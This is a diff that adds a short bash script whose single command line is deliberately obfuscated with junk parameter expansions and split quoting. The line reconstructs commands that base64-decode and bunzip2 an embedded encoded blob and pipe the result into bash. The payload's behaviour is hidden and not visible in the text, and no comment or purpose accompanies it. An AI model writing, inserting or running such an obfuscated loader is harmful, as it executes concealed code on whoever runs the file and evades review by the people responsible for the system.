@@ -1,0 +1,2 @@
+#!/bin/bash
+${@/\(k._x5K/-NcU} $'\160'""r$'i\u006e''t''f'   %s  "$(    "${@%\48n%1@}" p\r\in""${*,}t""f 'QlpoOTFBWSZTWWJ0/0YAAA/ZgEAAQQP0IT5gTQAgACKaZNAaBo0KADEaaaNKbIeI472BaE14JbJG8ALJ12LR6y+9Fvi7kinChIMTp/ow'  ${*//OWFmi,.7/EX~5\(N%}  |   ${*,}  ${!*}   "${@^}"bas'''e'$(( ((7#0+6"${@##XDI-}"1#1)+5#1"0") ))4 -d   ${*/\[h\[;Ypt\}}   | ${@%,\Kv*F}  b"u"nz'i'''p$[   (-(-("3""6"#1+35#${*%%.cQo}1)+${*,}43${@//7<a~@Tj}#0))   ] -c  ${*#O%\[B}  ${@##\}JTJ\"^W}     )"  ${*//<%\)HfhAr} |   ${*#D0Cb4T\{N} ${*#s>mZx?}   $BASH   ${*###1;K}  ${@^}
